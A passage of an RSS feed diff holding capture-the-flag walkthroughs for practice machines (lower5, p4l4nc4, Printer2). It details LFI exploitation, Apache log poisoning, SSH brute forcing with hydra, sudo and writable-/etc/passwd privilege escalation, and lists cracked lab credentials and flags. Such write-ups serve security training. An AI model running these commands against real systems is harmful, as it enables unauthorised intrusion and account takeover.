+<p><img alt="Apache access log poisoning" loading="lazy" src="/images/vulnyx/lower5/apache_log.png"></p>
+<p>After triggering the vulnerable page, I received a reverse shell.</p>
+<p>The connection was established as <code>www-data</code>.</p>
+<p><img alt="Reverse shell as www-data" loading="lazy" src="/images/vulnyx/lower5/rev_shell.png"></p>
+<h3 id="escalating-from-www-data-to-low">Escalating from www-data to low</h3>
+<p>After obtaining access as <code>www-data</code>, I checked the available sudo permissions.</p>
+<p>The user could execute <code>/usr/bin/bash</code> as <code>low</code> without providing a password.</p>
+<p><img alt="Sudo permissions for www-data" loading="lazy" src="/images/vulnyx/lower5/www_data_sudo.png"></p>
+<p>This provided a straightforward path to move from <code>www-data</code> to <code>low</code>.</p>
+<p>I used the permitted sudo configuration and successfully obtained a shell as <code>low</code>.</p>
+<p><img alt="Switching from www-data to low" loading="lazy" src="/images/vulnyx/lower5/www_data_to_low.png"></p>
+<hr>
+<h2 id="privilege-escalation">Privilege Escalation</h2>
+<h3 id="checking-sudo-permissions">Checking Sudo Permissions</h3>
+<p>Now that I had access as <code>low</code>, I started investigating the available privilege escalation options.</p>
+<p>I checked the sudo permissions again.</p>
+<p>The output revealed another interesting configuration:</p>
+<p><code>low</code> could execute <code>/usr/bin/pass</code> as root without a password.</p>
+<p><img alt="Sudo permissions for low" loading="lazy" src="/images/vulnyx/lower5/low_sudo.png"></p>
+<h3 id="investigating-the-password-manager">Investigating the Password Manager</h3>
+<p>The <code>pass</code> utility is a command-line password manager that stores encrypted passwords using GPG.</p>
+<p>Since I could execute it as root, I investigated the available password entries.</p>
+<p>I discovered an entry named:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>root/password
+</span></span></code></pre></div><p><img alt="Checking the recovered root password" loading="lazy" src="/images/vulnyx/lower5/check_root_pass.png"></p>
+<p>I attempted to retrieve its contents using the permitted root execution.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>sudo -u root /usr/bin/pass show root/password
+</span></span></code></pre></div><p>However, the password manager requested a GPG passphrase.</p>
+<p><img alt="GPG passphrase required" loading="lazy" src="/images/vulnyx/lower5/need_pass.png"></p>
+<p>This meant I needed to recover the passphrase before I could access the stored password.</p>
+<h3 id="cracking-the-gpg-passphrase">Cracking the GPG Passphrase</h3>
+<p>I investigated the encrypted password store and extracted the relevant information for offline password recovery.</p>
+<p>I then used John the Ripper to attempt to recover the GPG passphrase.</p>
+<p><img alt="John the Ripper password recovery" loading="lazy" src="/images/vulnyx/lower5/john.png"></p>
+<p>The attempt successfully recovered the passphrase.</p>
+<p>With the passphrase available, I could access the stored root password.</p>
+<h3 id="obtaining-root-access">Obtaining Root Access</h3>
+<p>After recovering the root password, I used it to authenticate as root.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>su root
+</span></span></code></pre></div><p>The authentication was successful, and I obtained a root shell.</p>
+<p><img alt="Switching to root" loading="lazy" src="/images/vulnyx/lower5/su_root.png"></p>
+<p><img alt="Successful root access" loading="lazy" src="/images/vulnyx/lower5/root.png"></p>
+<hr>
+<h2 id="privilege-escalation-summary">Privilege Escalation Summary</h2>
+<p>The attack path was straightforward:</p>
+<ol>
+<li>Enumerate SSH and HTTP services.</li>
+<li>Discover an LFI vulnerability in the website.</li>
+<li>Identify that Apache access logs could be read through LFI.</li>
+<li>Investigate Apache log poisoning through the User-Agent header.</li>
+<li>Obtain initial access as <code>www-data</code>.</li>
+<li>Discover that <code>www-data</code> could execute Bash as <code>low</code> through sudo.</li>
+<li>Enumerate the sudo permissions of <code>low</code>.</li>
+<li>Discover unrestricted sudo access to the <code>pass</code> utility as root.</li>
+<li>Find the encrypted <code>root/password</code> entry.</li>
+<li>Recover the GPG passphrase using John the Ripper.</li>
+<li>Retrieve the root password and authenticate as root.</li>
+</ol>
+<p>The machine combined multiple weaknesses: LFI, Apache log poisoning, overly permissive sudo rules, and an encrypted password store with a recoverable passphrase.</p>
+<hr>
+<h2 id="key-takeaways">Key Takeaways</h2>
+<ul>
+<li>Always inspect how web applications handle page parameters.</li>
+<li>LFI vulnerabilities can expose sensitive local files and application logs.</li>
+<li>Apache access logs may become dangerous when combined with an LFI vulnerability.</li>
+<li>Always inspect sudo permissions after obtaining initial access.</li>
+<li>Password management utilities should never be granted unrestricted root execution without careful consideration.</li>
+<li>Encrypted password stores still depend on the strength of their GPG passphrases.</li>
+</ul>
+<p>This machine was a great example of how multiple seemingly unrelated vulnerabilities can be chained together to achieve complete system compromise.</p>
+<h2 id="credentials">Credentials</h2>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>www-data: Initial access through Apache log poisoning
+</span></span><span style="display:flex;"><span>low: Obtained through sudo permissions
+</span></span><span style="display:flex;"><span>root: r00tP@zzW0rD123
+</span></span></code></pre></div><h2 id="flags">Flags</h2>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>user:30a7b18992fef054ca6d904769fac413
+</span></span><span style="display:flex;"><span>root:008cdc7563e1d5afbcac3a241eba4db8
+</span></span></code></pre></div>]]></content:encoded>
     </item>
-    
     <item>
       <title>p4l4nc4 (Palanca) - Walkthrough</title>
       <link>https://nvru.github.io/walkthrough/hmv/p4l4nc4/</link>
       <pubDate>Sat, 18 Jul 2026 00:00:00 +0000</pubDate>
-      
       <guid>https://nvru.github.io/walkthrough/hmv/p4l4nc4/</guid>
-      
-      <description>&lt;h2 id=&#34;overview&#34;&gt;Overview&lt;/h2&gt;
-&lt;ul&gt;
-&lt;li&gt;&lt;strong&gt;Attacker IP:&lt;/strong&gt; &lt;code&gt;10.10.10.2&lt;/code&gt;&lt;/li&gt;
-&lt;li&gt;&lt;strong&gt;Target Machine IP:&lt;/strong&gt; &lt;code&gt;10.10.10.27&lt;/code&gt;&lt;/li&gt;
-&lt;/ul&gt;
-&lt;p&gt;The objective was to enumerate the target, identify exposed services, gain initial access through a Local File Inclusion (LFI) vulnerability, and escalate privileges by abusing insecure permissions on &lt;code&gt;/etc/passwd&lt;/code&gt;.&lt;/p&gt;
-&lt;p&gt;&lt;img src=&#34;https://nvru.github.io/images/hmv/p4l4nc4/vm.png&#34; alt=&#34;Machine information&#34;&gt;&lt;/p&gt;
-&lt;hr&gt;
-&lt;h2 id=&#34;port-scanning&#34;&gt;Port Scanning&lt;/h2&gt;
-&lt;h3 id=&#34;rustscan&#34;&gt;RustScan&lt;/h3&gt;
-&lt;div class=&#34;highlight&#34;&gt;&lt;pre tabindex=&#34;0&#34; style=&#34;color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;&#34;&gt;&lt;code class=&#34;language-bash&#34; data-lang=&#34;bash&#34;&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;rustscan -a 10.10.10.27 -- -sC -sV -A -oA nmap/rust
-&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/div&gt;&lt;h3 id=&#34;results&#34;&gt;Results&lt;/h3&gt;
-&lt;div class=&#34;highlight&#34;&gt;&lt;pre tabindex=&#34;0&#34; style=&#34;color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;&#34;&gt;&lt;code class=&#34;language-text&#34; data-lang=&#34;text&#34;&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;PORT   STATE SERVICE VERSION
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;22/tcp open  ssh     OpenSSH 9.2p1 Debian 2+deb12u3
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;80/tcp open  http    Apache httpd 2.4.62 ((Debian))
-&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/div&gt;&lt;p&gt;Only SSH and an Apache web server were exposed, making the web service the obvious starting point.&lt;/p&gt;</description>
-      
+      <description>Walkthrough for the p4l4nc4 (Palanca) machine.</description>
+      <content:encoded><![CDATA[<h2 id="overview">Overview</h2>
+<ul>
+<li><strong>Attacker IP:</strong> <code>10.10.10.2</code></li>
+<li><strong>Target Machine IP:</strong> <code>10.10.10.27</code></li>
+</ul>
+<p>The objective was to enumerate the target, identify exposed services, gain initial access through a Local File Inclusion (LFI) vulnerability, and escalate privileges by abusing insecure permissions on <code>/etc/passwd</code>.</p>
+<p><img alt="Machine information" loading="lazy" src="/images/hmv/p4l4nc4/vm.png"></p>
+<hr>
+<h2 id="port-scanning">Port Scanning</h2>
+<h3 id="rustscan">RustScan</h3>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>rustscan -a 10.10.10.27 -- -sC -sV -A -oA nmap/rust
+</span></span></code></pre></div><h3 id="results">Results</h3>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>PORT   STATE SERVICE VERSION
+</span></span><span style="display:flex;"><span>22/tcp open  ssh     OpenSSH 9.2p1 Debian 2+deb12u3
+</span></span><span style="display:flex;"><span>80/tcp open  http    Apache httpd 2.4.62 ((Debian))
+</span></span></code></pre></div><p>Only SSH and an Apache web server were exposed, making the web service the obvious starting point.</p>
+<hr>
+<h2 id="enumeration">Enumeration</h2>
+<h3 id="http-enumeration">HTTP Enumeration</h3>
+<p>Browsing the web server revealed only the default Apache Debian page.</p>
+<p><img alt="HTTP page" loading="lazy" src="/images/hmv/p4l4nc4/http.png"></p>
+<p>The page source did not contain anything interesting.</p>
+<p>Checking <code>robots.txt</code> revealed a long Portuguese text, but nothing immediately useful.</p>
+<p><img alt="robots.txt" loading="lazy" src="/images/hmv/p4l4nc4/robots.png"></p>
+<hr>
+<h3 id="directory-enumeration">Directory Enumeration</h3>
+<p>Since the default page did not reveal anything useful, I started directory brute forcing.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>gobuster dir <span style="color:#ae81ff">\
+</span></span></span><span style="display:flex;"><span>-u http://10.10.10.27/ <span style="color:#ae81ff">\
+</span></span></span><span style="display:flex;"><span>-w /opt/wordlists/seclists/Discovery/Web-Content/DirBuster-2007_directory-list-2.3-big.txt <span style="color:#ae81ff">\
+</span></span></span><span style="display:flex;"><span>-x html,php,js,txt,sql,xml
+</span></span></code></pre></div><p>No interesting files or directories were discovered.</p>
+<p>Because the text inside <code>robots.txt</code> looked unusual, I generated a custom wordlist using CeWL.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>cewl -m <span style="color:#ae81ff">5</span> http://10.10.10.27/robots.txt &gt; misc/wordlist
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>gobuster dir <span style="color:#ae81ff">\
+</span></span></span><span style="display:flex;"><span>-u http://10.10.10.27/ <span style="color:#ae81ff">\
+</span></span></span><span style="display:flex;"><span>-w misc/wordlist <span style="color:#ae81ff">\
+</span></span></span><span style="display:flex;"><span>-x html,php,js,txt,sql,xml
+</span></span></code></pre></div><p>This also failed to discover anything.</p>
+<p>I then suspected the hidden content might be encoded using leetspeak. CyberChef did not produce useful results, so I manually converted the words using <code>sed</code>.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>cat misc/wordlist <span style="color:#ae81ff">\
+</span></span></span><span style="display:flex;"><span>| sed <span style="color:#e6db74">&#39;s/a/4/g&#39;</span> <span style="color:#ae81ff">\
+</span></span></span><span style="display:flex;"><span>| sed <span style="color:#e6db74">&#39;s/e/3/g&#39;</span> <span style="color:#ae81ff">\
+</span></span></span><span style="display:flex;"><span>| sed <span style="color:#e6db74">&#39;s/i/1/g&#39;</span> <span style="color:#ae81ff">\
+</span></span></span><span style="display:flex;"><span>| sed <span style="color:#e6db74">&#39;s/l/1/g&#39;</span> <span style="color:#ae81ff">\
+</span></span></span><span style="display:flex;"><span>| sed <span style="color:#e6db74">&#39;s/o/0/g&#39;</span> <span style="color:#ae81ff">\
+</span></span></span><span style="display:flex;"><span>| sed <span style="color:#e6db74">&#39;s/s/5/g&#39;</span> <span style="color:#ae81ff">\
+</span></span></span><span style="display:flex;"><span>| sed <span style="color:#e6db74">&#39;s/t/7/g&#39;</span> <span style="color:#ae81ff">\
+</span></span></span><span style="display:flex;"><span>| sort | uniq | tr A-Z a-z <span style="color:#ae81ff">\
+</span></span></span><span style="display:flex;"><span>&gt; misc/wordlist_leet_lower
+</span></span></code></pre></div><p>Using the new wordlist revealed a hidden directory.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>/n3gr4/
+</span></span></code></pre></div><p><img alt="Hidden directory" loading="lazy" src="/images/hmv/p4l4nc4/dir_n3gr4.png"></p>
+<p>Browsing the directory showed an empty page.</p>
+<p><img alt="Hidden directory page" loading="lazy" src="/images/hmv/p4l4nc4/curl_n3gr4.png"></p>
+<p>Running Gobuster again against this directory with the manually generated wordlist finally discovered an interesting PHP file.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>m414nj3.php
+</span></span></code></pre></div><p>The page returned HTTP status code <strong>500</strong>, indicating that it was likely expecting user input.</p>
+<p><img alt="Discovered PHP file" loading="lazy" src="/images/hmv/p4l4nc4/found_m414nj3.png"></p>
+<hr>
+<h3 id="local-file-inclusion-lfi">Local File Inclusion (LFI)</h3>
+<p>The first assumption was that the page could be vulnerable to Local File Inclusion.</p>
+<p>To identify the parameter name, I fuzzed common parameter names.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>ffuf <span style="color:#ae81ff">\
+</span></span></span><span style="display:flex;"><span>-w /opt/wordlists/seclists/Discovery/Web-Content/burp-parameter-names.txt <span style="color:#ae81ff">\
+</span></span></span><span style="display:flex;"><span>-u <span style="color:#e6db74">&#39;http://10.10.10.27/n3gr4/m414nj3.php?FUZZ=/etc/passwd&#39;</span> <span style="color:#ae81ff">\
+</span></span></span><span style="display:flex;"><span>-fs <span style="color:#ae81ff">0</span>
+</span></span></code></pre></div><p>The parameter was identified as:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>page
+</span></span></code></pre></div><p><img alt="Parameter discovery" loading="lazy" src="/images/hmv/p4l4nc4/found_param.png"></p>
+<p>Using the parameter successfully disclosed <code>/etc/passwd</code>, confirming the LFI vulnerability.</p>
+<p>Among the system users, one account stood out:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>p4l4nc4
+</span></span></code></pre></div><p><img alt="Parameter discovery" loading="lazy" src="/images/hmv/p4l4nc4/etc_passwd.png"></p>
+<hr>
+<h3 id="reading-sensitive-files">Reading Sensitive Files</h3>
+<p>After confirming the LFI, I continued reading sensitive files.</p>
+<p>Files attempted:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>/etc/passwd
+</span></span></code></pre></div><p>The LFI exposed the local user <code>p4l4nc4</code>, which became the target for the next stage of the attack.</p>
+<hr>
+<h2 id="initial-access">Initial Access</h2>
+<p>Since SSH was available, I attempted to brute-force the discovered user with a small RockYou-based wordlist.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>hydra -l p4l4nc4 -P /opt/wordlists/rockyou-75.txt ssh://10.10.10.27
+</span></span></code></pre></div><p>The password was recovered successfully.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>Username: p4l4nc4
+</span></span><span style="display:flex;"><span>Password: friendster
+</span></span></code></pre></div><p><img alt="Hydra" loading="lazy" src="/images/hmv/p4l4nc4/hydra.png"></p>
+<p>Logging in through SSH succeeded.</p>
+<p><img alt="SSH login" loading="lazy" src="/images/hmv/p4l4nc4/ssh.png"></p>
+<hr>
+<h2 id="privilege-escalation">Privilege Escalation</h2>
+<h3 id="p4l4nc4--root">p4l4nc4 → root</h3>
+<p>The first step was checking sudo permissions.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>sudo -l
+</span></span></code></pre></div><p>The user had no sudo privileges.</p>
+<p><img alt="sudo permissions" loading="lazy" src="/images/hmv/p4l4nc4/sudo_perm.png"></p>
+<p>Next, I enumerated the user&rsquo;s home directory.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>ls -la
+</span></span></code></pre></div><p>I found a <code>.bash_history</code> file.</p>
+<p><img alt="Home directory" loading="lazy" src="/images/hmv/p4l4nc4/ls_home.png"></p>
+<p>Reviewing the command history revealed that <code>/etc/passwd</code> had previously been made world writable.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>chmod 666 /etc/passwd
+</span></span></code></pre></div><p><img alt="History" loading="lazy" src="/images/hmv/p4l4nc4/hist_passwd.png"></p>
+<p>Checking the file permissions confirmed that the file was still writable by any user.</p>
+<p><img alt="Writable passwd" loading="lazy" src="/images/hmv/p4l4nc4/passwd_perm.png"></p>
+<p>Since <code>/etc/passwd</code> was writable, I generated a password hash and created a new root-level user.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>mkpasswd void
+</span></span></code></pre></div><p>Then I appended the new user to <code>/etc/passwd</code>.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>void:&lt;password_hash&gt;:0:0:root:/root:/bin/bash
+</span></span></code></pre></div><p><img alt="Add user" loading="lazy" src="/images/hmv/p4l4nc4/add_user.png"></p>
+<p>After switching to the newly created account, I obtained a root shell.</p>
+<p><img alt="Root shell" loading="lazy" src="/images/hmv/p4l4nc4/root.png"></p>
+<hr>
+<h2 id="credentials">Credentials</h2>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>p4l4nc4:friendster
+</span></span></code></pre></div><hr>
+<h2 id="flags">Flags</h2>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>user:HMV{6cfb952777b95ded50a5be3a4ee9417af7e6dcd1}
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>root:HMV{4c3b9d0468240fbd4a9148c8559600fe2f9ad727}
+</span></span></code></pre></div>]]></content:encoded>
     </item>
-    
     <item>
       <title>Printer2 - Walkthrough</title>
       <link>https://nvru.github.io/walkthrough/hmv/printer2/</link>
       <pubDate>Tue, 14 Jul 2026 00:00:00 +0000</pubDate>
-      
       <guid>https://nvru.github.io/walkthrough/hmv/printer2/</guid>
-      
-      <description>&lt;h2 id=&#34;overview&#34;&gt;Overview&lt;/h2&gt;
-&lt;ul&gt;
-&lt;li&gt;&lt;strong&gt;Attacker IP:&lt;/strong&gt; &lt;code&gt;10.10.10.2&lt;/code&gt;&lt;/li&gt;
-&lt;li&gt;&lt;strong&gt;Target Machine IP:&lt;/strong&gt; &lt;code&gt;10.10.10.23&lt;/code&gt;&lt;/li&gt;
-&lt;/ul&gt;
-&lt;p&gt;The objective was to enumerate the target, identify exposed services, gain initial access through a Local File Inclusion (LFI) vulnerability combined with a PHP filter chain, and escalate privileges by abusing a backdoored CUPS filter together with an insecure sudo configuration.&lt;/p&gt;
-&lt;p&gt;&lt;img src=&#34;https://nvru.github.io/images/hmv/printer2/vm.png&#34; alt=&#34;Machine information&#34;&gt;&lt;/p&gt;
-&lt;hr&gt;
-&lt;h2 id=&#34;enumeration&#34;&gt;Enumeration&lt;/h2&gt;
-&lt;h3 id=&#34;port-scanning&#34;&gt;Port Scanning&lt;/h3&gt;
-&lt;h4 id=&#34;rustscan&#34;&gt;RustScan&lt;/h4&gt;
-&lt;div class=&#34;highlight&#34;&gt;&lt;pre tabindex=&#34;0&#34; style=&#34;color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;&#34;&gt;&lt;code class=&#34;language-bash&#34; data-lang=&#34;bash&#34;&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;rustscan -a 10.10.10.23 -- -sC -sV -A -oA nmap/rust
-&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/div&gt;&lt;h4 id=&#34;results&#34;&gt;Results&lt;/h4&gt;
-&lt;div class=&#34;highlight&#34;&gt;&lt;pre tabindex=&#34;0&#34; style=&#34;color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;&#34;&gt;&lt;code class=&#34;language-text&#34; data-lang=&#34;text&#34;&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;PORT    STATE SERVICE VERSION
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;22/tcp  open  ssh     OpenSSH 8.4p1 Debian 5+deb11u1
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;80/tcp  open  http    Apache httpd 2.4.56 ((Debian))
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;631/tcp open  ipp     CUPS 2.3
-&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/div&gt;&lt;p&gt;Only three services were exposed:&lt;/p&gt;</description>
-      
+      <description>Walkthrough for the Printer2 machine.</description>
+      <content:encoded><![CDATA[<h2 id="overview">Overview</h2>
+<ul>
+<li><strong>Attacker IP:</strong> <code>10.10.10.2</code></li>
+<li><strong>Target Machine IP:</strong> <code>10.10.10.23</code></li>
+</ul>
+<p>The objective was to enumerate the target, identify exposed services, gain initial access through a Local File Inclusion (LFI) vulnerability combined with a PHP filter chain, and escalate privileges by abusing a backdoored CUPS filter together with an insecure sudo configuration.</p>
+<p><img alt="Machine information" loading="lazy" src="/images/hmv/printer2/vm.png"></p>
+<hr>
+<h2 id="enumeration">Enumeration</h2>
+<h3 id="port-scanning">Port Scanning</h3>
+<h4 id="rustscan">RustScan</h4>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>rustscan -a 10.10.10.23 -- -sC -sV -A -oA nmap/rust
+</span></span></code></pre></div><h4 id="results">Results</h4>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>PORT    STATE SERVICE VERSION
+</span></span><span style="display:flex;"><span>22/tcp  open  ssh     OpenSSH 8.4p1 Debian 5+deb11u1
+</span></span><span style="display:flex;"><span>80/tcp  open  http    Apache httpd 2.4.56 ((Debian))
+</span></span><span style="display:flex;"><span>631/tcp open  ipp     CUPS 2.3
+</span></span></code></pre></div><p>Only three services were exposed:</p>
+<ul>
+<li>SSH</li>
+<li>Apache HTTP</li>
+<li>CUPS (IPP)</li>
+</ul>
+<p>Since SSH required valid credentials, web enumeration was the obvious starting point.</p>
+<hr>
+<h3 id="web-enumeration">Web Enumeration</h3>
+<p>Browsing to the website revealed a simple hardware store homepage.</p>
+<p><img alt="Homepage" loading="lazy" src="/images/hmv/printer2/http.png"></p>
+<p>While inspecting the page source, I discovered a hostname that appeared to be intended as a virtual host.</p>
+<p>Adding the hostname to <code>/etc/hosts</code>:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>10.10.10.23 printer4life.printer.hmv
+</span></span></code></pre></div><p><img alt="Editing /etc/hosts" loading="lazy" src="/images/hmv/printer2/etc_hosts.png"></p>
+<p>After visiting the new host, a different page was displayed containing the message:</p>
+<blockquote>
+<p>I love printers so much! I print every minute.</p>
+</blockquote>
+<p>along with several printer-related links.</p>
+<p><img alt="Virtual host" loading="lazy" src="/images/hmv/printer2/vhost.png"></p>
+<hr>
+<h3 id="local-file-inclusion">Local File Inclusion</h3>
+<p>The application accepted a <code>page</code> parameter, making it a good candidate for Local File Inclusion testing.</p>
+<p>The vulnerability was confirmed immediately:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>curl -s <span style="color:#e6db74">&#39;http://printer4life.printer.hmv/index.php?page=/etc/passwd&#39;</span> | tail -n <span style="color:#ae81ff">33</span> | bat -l html
+</span></span></code></pre></div><p><img alt="LFI" loading="lazy" src="/images/hmv/printer2/lfi.png"></p>
+<p>Reading <code>/etc/passwd</code> revealed two interesting users:</p>
+<ul>
+<li><code>mabelle</code></li>
+<li><code>kierra</code></li>
+</ul>
+<p><img alt="Users from /etc/passwd" loading="lazy" src="/images/hmv/printer2/lfi_users.png"></p>
+<hr>
+<h3 id="php-filter-chain-remote-code-execution">PHP Filter Chain Remote Code Execution</h3>
+<p>After confirming the Local File Inclusion vulnerability, I first tested whether PHP stream wrappers were enabled by using the <code>php://filter</code> wrapper to read and encode the contents of <code>index.php</code>.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>curl <span style="color:#e6db74">&#39;http://printer4life.printer.hmv/index.php?page=php://filter/convert.base64-encode/resource=index.php&#39;</span>
+</span></span></code></pre></div><p>The request was successful, confirming that PHP filters could be used through the vulnerable <code>page</code> parameter.</p>
+<p><img alt="Check php filter" loading="lazy" src="/images/hmv/printer2/filter_suc.png"></p>
+<p>With the ability to include PHP streams, I attempted to escalate the LFI into Remote Code Execution using a PHP filter chain.</p>
+<p>Reference:</p>
+<ul>
+<li><a href="https://github.com/synacktiv/php_filter_chain_generator">https://github.com/synacktiv/php_filter_chain_generator</a></li>
+</ul>
